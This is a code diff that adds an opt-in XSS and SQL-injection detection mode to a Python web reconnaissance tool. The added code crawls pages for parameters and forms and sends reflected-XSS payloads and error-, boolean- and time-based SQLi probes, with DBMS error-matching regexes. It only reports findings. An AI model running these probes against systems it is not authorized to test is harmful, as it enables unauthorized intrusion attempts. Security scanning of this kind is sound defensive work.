@@ -33,7 +33,7 @@ except ImportError:
     sys.exit("[-] Missing dependency: pip install requests")
 
 PROG = "pathfinder"
-VERSION = "0.3.0"
+VERSION = "0.4.0"
 UA = "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 Chrome/131.0"
 
 # ----------------------------------------------------------- tech stacks
@@ -402,8 +402,10 @@ class Pathfinder:
         self._scan_ports = False
         self._no_dedup = False
         self._no_title = False
+        self._vuln = False
         self.not_found = None
         self.open_services = []
+        self.vulns = []
 
     def _throttle(self):
         elapsed = time.time() - self.last_request
@@ -585,6 +587,20 @@ class Pathfinder:
                 if len(items) >= 5 and size != "?":
                     print(f"[!] SPA catch-all: {len(items)} paths return same size ({size}b) — marking as noisy")
 
+        # Phase 13: Vulnerability detection
+        self.vulns = []
+        if getattr(self, '_vuln', False):
+            print("[*] Phase 9: Scanning for XSS and SQLi...")
+            self.vulns = detect_vulns(self.base_url, all_results, self.session,
+                                      self._throttle, self._count)
+            if self.vulns:
+                print(f"[+] {len(self.vulns)} potential vulnerabilities found")
+                for v in self.vulns:
+                    print(f"    [{v['type']}] {v['url']}?{v['param']}= "
+                          f"({v['detail']})")
+            else:
+                print("[+] No vulnerabilities detected")
+
         self.open_services = open_services
         return all_results, sorted(tech)
 
@@ -626,9 +642,263 @@ def mutate(path):
     return mutations
 
 
+# ---------------------------------------------------------------- vuln scan
+
+import hashlib as _hashlib
+
+XSS_PAYLOADS = [
+    "<script>alert(1)</script>",
+    '"><svg/onload=alert(1)>',
+    "'><img src=x onerror=alert(1)>",
+    "<img src=x onerror=alert(1)>",
+]
+
+SQLI_ERROR_PATTERNS = {
+    "MySQL": [
+        r"SQL syntax.*?MySQL",
+        r"check the manual that (corresponds to|fits) your MySQL server version",
+        r"Warning.*?\Wmysqli?_",
+        r"MySQLSyntaxErrorException",
+        r"Unknown column '[^']+' in 'field list'",
+        r"valid MySQL result",
+    ],
+    "MariaDB": [r"check the manual that (corresponds to|fits) your MariaDB server version"],
+    "PostgreSQL": [
+        r"PostgreSQL.*?ERROR",
+        r"ERROR:\s+syntax error at or near",
+        r"Warning.*?\Wpg_",
+        r"PSQLException",
+        r"PG::SyntaxError",
+    ],
+    "Microsoft SQL Server": [
+        r"Unclosed quotation mark after the character string",
+        r"\[SQL Server\]",
+        r"ODBC SQL Server Driver",
+        r"System\.Data\.SqlClient",
+    ],
+    "Oracle": [
+        r"\bORA-\d{5}",
+        r"quoted string not properly terminated",
+        r"Oracle error",
+        r"SQL command not properly ended",
+    ],
+    "SQLite": [
+        r"SQLiteException",
+        r"\[SQLITE_ERROR\]",
+        r"sqlite3\.OperationalError",
+        r"SQLite error \d+",
+        r"Warning.*?\Wsqlite_",
+    ],
+    "Access": [
+        r"Microsoft Access \d+ Driver",
+        r"JET Database Engine",
+        r"Syntax error \(missing operator\) in query expression",
+    ],
+    "DB2": [r"DB2 SQL error", r"SQLCODE[=:\d, -]+SQLSTATE", r"\bdb2_\w+\("],
+    "Generic": [
+        r"You have an error in your SQL syntax",
+        r"Unclosed quotation mark",
+        r"SQL(?:State|Exception|Server)",
+        r"\[Microsoft\]\[ODBC",
+        r"SQL syntax error",
+    ],
+}
+
+SQLI_ERROR_PROBES = ["'", '"', "')", "1' -- -", "' OR '1'='1' -- -", "1 AND 1=1"]
+
+SQLI_BOOLEAN_PAIRS = [
+    ("1 AND 1=1", "1 AND 1=2"),
+    ("1' AND '1'='1", "1' AND '1'='2"),
+]
+
+SQLI_TIME_PAYLOADS = [
+    "1 AND SLEEP(3)",
+    "1' AND SLEEP(3)-- -",
+    "1 AND BENCHMARK(3000000,MD5(1))",
+    "1;SELECT SLEEP(3)",
+]
+
+
+def inject_param(url, param, value):
+    """Return a copy of URL with the given query param replaced by value."""
+    u = urllib.parse.urlparse(url)
+    q = dict(urllib.parse.parse_qsl(u.query, keep_blank_values=True))
+    q[param] = value
+    return urllib.parse.urlunparse(u._replace(query=urllib.parse.urlencode(q)))
+
+
+def find_params(base_url, results, session, throttle=None, on_request=None):
+    """Collect injectable (url, param, method) from query links and forms."""
+    targets = {}
+    seen = set()
+
+    def add(url, param, method, value):
+        key = (url, param, method)
+        if key not in seen:
+            seen.add(key)
+            targets[key] = value
+
+    paths = {"/"}
+    for path, status, _, _ in results:
+        if status == 200:
+            paths.add(path)
+
+    for path in sorted(paths):
+        full = base_url + path
+        try:
+            if throttle:
+                throttle()
+            r = session.get(full, timeout=8, verify=False, allow_redirects=True)
+            if on_request:
+                on_request()
+            body = r.text
+        except Exception:
+            continue
+
+        # query strings in links / scripts
+        for m in re.finditer(r'''<(?:a|link|script|img|form)[^>]+(?:href|src)=["\']([^"\']+)["\']''',
+                             body, re.I):
+            link = urllib.parse.urljoin(full, m.group(1))
+            up = urllib.parse.urlparse(link)
+            if not up.query:
+                continue
+            base_link = urllib.parse.urlunparse(
+                (up.scheme, up.netloc, up.path, "", "", ""))
+            for k, v in urllib.parse.parse_qsl(up.query):
+                add(base_link, k, "GET", v)
+
+        # forms
+        for fm in re.finditer(r"<form\b[^>]*>.*?</form>", body, re.I | re.S):
+            ftag = fm.group(0)
+            am = re.search(r'action=["\']([^"\']*)["\']', ftag, re.I)
+            action = am.group(1) if am else "."
+            action_url = urllib.parse.urljoin(full, action)
+            method = "POST" if re.search(r'method=["\']post["\']', ftag, re.I) else "GET"
+            for inp in re.finditer(r"<input\b[^>]*>", ftag, re.I):
+                itag = inp.group(0)
+                nm = re.search(r'name=["\']([^"\']+)["\']', itag, re.I)
+                if not nm:
+                    continue
+                tm = re.search(r'type=["\']([^"\']+)["\']', itag, re.I)
+                ttype = tm.group(1).lower() if tm else "text"
+                if ttype in ("submit", "button", "image", "reset", "file", "password"):
+                    continue
+                add(action_url, nm.group(1), method, "")
+
+    return [(u, p, m, v) for (u, p, m), v in targets.items()]
+
+
+def _req(session, method, url, param, value, timeout=8, throttle=None, on_request=None):
+    if throttle:
+        throttle()
+    if method == "GET":
+        r = session.get(inject_param(url, param, value), timeout=timeout,
+                        verify=False, allow_redirects=False)
+    else:
+        r = session.post(url, data={param: value}, timeout=timeout,
+                         verify=False, allow_redirects=False)
+    if on_request:
+        on_request()
+    return r
+
+
+def check_xss(session, url, param, method, throttle=None, on_request=None):
+    for payload in XSS_PAYLOADS:
+        try:
+            r = _req(session, method, url, param, payload, throttle=throttle,
+                     on_request=on_request)
+            if payload in r.text:
+                return payload
+        except Exception:
+            continue
+    return None
+
+
+def check_sqli_error(session, url, param, method, throttle=None, on_request=None):
+    for probe in SQLI_ERROR_PROBES:
+        try:
+            r = _req(session, method, url, param, probe, throttle=throttle,
+                     on_request=on_request)
+            for dbms, pats in SQLI_ERROR_PATTERNS.items():
+                for pat in pats:
+                    if re.search(pat, r.text, re.I):
+                        return dbms
+        except Exception:
+            continue
+    return None
+
+
+def check_sqli_boolean(session, url, param, method, base_value,
+                       throttle=None, on_request=None):
+    def stripped(v):
+        r = _req(session, method, url, param, v, throttle=throttle,
+                 on_request=on_request)
+        body = r.text.replace(v, "")
+        return r.status_code, len(body), _hashlib.md5(body.encode()).hexdigest()
+
+    try:
+        baseline = stripped(base_value or "1")
+    except Exception:
+        return None
+    for true_v, false_v in SQLI_BOOLEAN_PAIRS:
+        try:
+            tr = stripped(true_v)
+            fr = stripped(false_v)
+        except Exception:
+            continue
+        if tr != fr and tr[1:3] == baseline[1:3]:
+            return "boolean-blind"
+    return None
+
+
+def check_sqli_time(session, url, param, method, throttle=None, on_request=None):
+    def fetch(v, timeout=8):
+        t0 = time.time()
+        try:
+            _req(session, method, url, param, v, timeout=timeout,
+                 throttle=throttle, on_request=on_request)
+            return time.time() - t0
+        except Exception:
+            return 0.0
+
+    baseline = fetch("1")
+    for payload in SQLI_TIME_PAYLOADS:
+        dt = fetch(payload, timeout=12)
+        if dt - baseline > 2.5:
+            return f"time-based ({dt:.1f}s)"
+    return None
+
+
+def detect_vulns(base_url, results, session, throttle=None, on_request=None):
+    """Run XSS + SQLi checks against discovered parameters. Returns list."""
+    vulns = []
+    params = find_params(base_url, results, session, throttle, on_request)
+    for url, param, method, value in params:
+        xss = check_xss(session, url, param, method, throttle, on_request)
+        if xss:
+            vulns.append({"type": "XSS", "url": url, "param": param,
+                          "method": method, "detail": "reflected: " + xss})
+        sqli = check_sqli_error(session, url, param, method, throttle, on_request)
+        if sqli:
+            vulns.append({"type": "SQLi", "url": url, "param": param,
+                          "method": method, "detail": f"error-based ({sqli})"})
+        else:
+            found = check_sqli_boolean(session, url, param, method, value,
+                                       throttle, on_request)
+            if found:
+                vulns.append({"type": "SQLi", "url": url, "param": param,
+                              "method": method, "detail": found})
+            else:
+                t = check_sqli_time(session, url, param, method, throttle, on_request)
+                if t:
+                    vulns.append({"type": "SQLi", "url": url, "param": param,
+                                  "method": method, "detail": t})
+    return vulns
+
+
 # ------------------------------------------------------------------ report
 
-def render(results, tech, verbose=False, open_services=None):
+def render(results, tech, verbose=False, open_services=None, vulns=None):
     print(f"\n  pathfinder — {len(results)} paths discovered"
           f" (tech: {', '.join(tech) or 'unknown'})")
     print("  " + "-" * 56)
@@ -670,6 +940,11 @@ def render(results, tech, verbose=False, open_services=None):
             panel_str = f" -> {panels}" if panels else ""
             print(f"    {svc['port']}/tcp  {svc['service']}{panel_str}")
 
+    if vulns:
+        print(f"\n  [VULNERABILITIES]")
+        for v in vulns:
+            print(f"    [{v['type']}] {v['url']}?{v['param']}= ({v['detail']})")
+
 
 # ------------------------------------------------------------------ main
 
@@ -698,6 +973,8 @@ def main():
                         help="scan common ports for open services and admin panels")
     parser.add_argument("--no-dedup", action="store_true",
                         help="disable SPA catch-all filtering")
+    parser.add_argument("--vuln", action="store_true",
+                        help="scan discovered params for XSS and SQLi")
     parser.add_argument("--no-title", action="store_true",
                         help="skip <title> lookups (fewer requests)")
     parser.add_argument("--cookie", help="session cookie(s), e.g. 'sessionid=abc123'")
@@ -755,6 +1032,7 @@ def main():
     pf._scan_ports = args.scan_ports
     pf._no_dedup = args.no_dedup
     pf._no_title = args.no_title
+    pf._vuln = args.vuln
 
     try:
         results, tech = pf.run()
@@ -770,6 +1048,7 @@ def main():
             "results": [{"path": p, "status": s, "size": sz, "title": t}
                         for p, s, sz, t in results],
             "open_services": getattr(pf, 'open_services', []),
+            "vulns": getattr(pf, 'vulns', []),
             "custom_404": getattr(pf, 'not_found', None),
             "timestamp": time.strftime("%Y-%m-%dT%H:%M:%SZ", time.gmtime()),
             "requests_made": pf.crawl_count,
@@ -778,7 +1057,9 @@ def main():
             json.dump(report, f, indent=2)
         print(f"\n[*] JSON report saved to {args.output}")
     else:
-        render(results, tech, args.verbose, open_services=getattr(pf, 'open_services', []))
+        render(results, tech, args.verbose,
+               open_services=getattr(pf, 'open_services', []),
+               vulns=getattr(pf, 'vulns', []))
 
     print(f"\n[*] Requests made: {pf.crawl_count}")
     print("[*] Paths only — verify manually before acting on anything.")
